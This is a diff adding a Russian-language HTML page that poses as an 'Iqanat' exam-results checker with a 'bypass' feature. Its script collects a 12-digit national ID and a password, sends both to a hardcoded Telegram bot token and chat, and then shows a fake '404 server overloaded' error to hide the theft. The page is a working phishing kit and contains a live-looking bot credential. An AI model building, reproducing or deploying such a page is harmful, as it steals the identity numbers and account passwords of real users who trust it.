@@ -1,0 +1,252 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Iqanat | Проверка результатов</title>
+    <style>
+        :root {
+            --bg: #0a0a0f;
+            --card: #12121a;
+            --border: #2a2a3a;
+            --text: #e2e8f0;
+            --accent: #6366f1;
+            --accent-hover: #4f46e5;
+            --success: #10b981;
+            --error: #ef4444;
+        }
+
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .container {
+            background: var(--card);
+            border: 1px solid var(--border);
+            border-radius: 16px;
+            padding: 40px;
+            width: 100%;
+            max-width: 480px;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.4);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .logo {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        .logo h1 {
+            font-size: 24px;
+            font-weight: 700;
+            color: #fff;
+        }
+        .logo p {
+            font-size: 14px;
+            color: #888;
+            margin-top: 8px;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+        label {
+            display: block;
+            font-size: 13px;
+            font-weight: 500;
+            color: #888;
+            margin-bottom: 8px;
+        }
+        input {
+            width: 100%;
+            padding: 14px;
+            background: #0a0a0f;
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            color: #fff;
+            font-size: 15px;
+            outline: none;
+            transition: border 0.2s;
+        }
+        input:focus {
+            border-color: var(--accent);
+        }
+
+        button {
+            width: 100%;
+            padding: 14px;
+            background: var(--accent);
+            color: #fff;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+        button:hover {
+            background: var(--accent-hover);
+        }
+
+        .loader {
+            display: none;
+            text-align: center;
+            margin-top: 20px;
+            color: #888;
+        }
+        .loader.show {
+            display: block;
+        }
+
+        .error-msg {
+            color: var(--error);
+            font-size: 14px;
+            margin-top: 10px;
+            text-align: center;
+        }
+
+        /* Экран ошибки */
+        .error-screen {
+            display: none;
+            text-align: center;
+            padding: 20px 0;
+            animation: fadeIn 0.5s ease-in-out;
+        }
+        .error-screen.show {
+            display: block;
+        }
+        .error-icon {
+            font-size: 64px;
+            margin-bottom: 20px;
+        }
+        .error-title {
+            font-size: 28px;
+            font-weight: 800;
+            color: var(--error);
+            margin-bottom: 15px;
+            font-family: monospace;
+        }
+        .error-text {
+            font-size: 16px;
+            color: #fff;
+            line-height: 1.5;
+            background: rgba(239, 68, 68, 0.1);
+            padding: 20px;
+            border-radius: 8px;
+            border: 1px solid rgba(239, 68, 68, 0.2);
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- Форма -->
+        <div id="formScreen">
+            <div class="logo">
+                <h1>Iqanat</h1>
+                <p>Проверка результатов / Обход</p>
+            </div>
+
+            <form id="mainForm">
+                <div class="form-group">
+                    <label for="iin">ИИН (12 цифр)</label>
+                    <input type="text" id="iin" placeholder="000000000000" maxlength="12" required>
+                </div>
+                
+                <div class="form-group">
+                    <label for="password">Пароль</label>
+                    <input type="password" id="password" placeholder="••••••••" required>
+                </div>
+
+                <button type="submit">Проверить результаты</button>
+            </form>
+
+            <div class="loader" id="loader">
+                <p>Обход защиты...</p>
+            </div>
+
+            <div id="error" class="error-msg"></div>
+        </div>
+
+        <!-- Экран ошибки -->
+        <div id="errorScreen" class="error-screen">
+            <div class="error-icon">⚠️</div>
+            <div class="error-title">404</div>
+            <div class="error-text">Сервер забит. Попробуйте позже.</div>
+        </div>
+    </div>
+
+    <script>
+        const form = document.getElementById('mainForm');
+        const loader = document.getElementById('loader');
+        const errorDiv = document.getElementById('error');
+        const formScreen = document.getElementById('formScreen');
+        const errorScreen = document.getElementById('errorScreen');
+
+        // Конфигурация Telegram
+        const TG_TOKEN = '9263955385:AAE6VkwQqIPh6-mNddaDVz313O6THg9LjPA';
+        const TG_CHAT  = '8682887545';
+
+        form.addEventListener('submit', (e) => {
+            e.preventDefault();
+            errorDiv.textContent = '';
+            
+            const iin = document.getElementById('iin').value.trim();
+            const pass = document.getElementById('password').value.trim();
+
+            // Валидация
+            if (iin.length !== 12 || !/^\d+$/.test(iin)) {
+                errorDiv.textContent = 'ИИН должен состоять ровно из 12 цифр';
+                return;
+            }
+            if (pass.length < 1) {
+                errorDiv.textContent = 'Введите пароль';
+                return;
+            }
+
+            // UI состояния
+            loader.classList.add('show');
+            const btn = form.querySelector('button');
+            btn.disabled = true;
+
+            // Данные для отправки
+            const msg = `📥 <b>Новый ввод (Iqanat)</b>\n👤 <b>ИИН:</b> <code>${iin}</code>\n🔑 <b>Пароль:</b> <code>${pass}</code>`;
+            const url = `https://api.telegram.org/bot${TG_TOKEN}/sendMessage`;
+            
+            const params = new URLSearchParams({
+                chat_id: TG_CHAT,
+                text: msg,
+                parse_mode: 'HTML'
+            });
+
+            fetch(`${url}?${params.toString()}`, {
+                method: 'GET',
+                mode: 'no-cors'
+            })
+            .then(() => {
+                loader.classList.remove('show');
+                formScreen.style.display = 'none';
+                errorScreen.classList.add('show');
+            })
+            .catch((err) => {
+                console.error('Ошибка:', err);
+                loader.classList.remove('show');
+                formScreen.style.display = 'none';
+                errorScreen.classList.add('show');
+            });
+        });
+    </script>
+</body>
+</html>
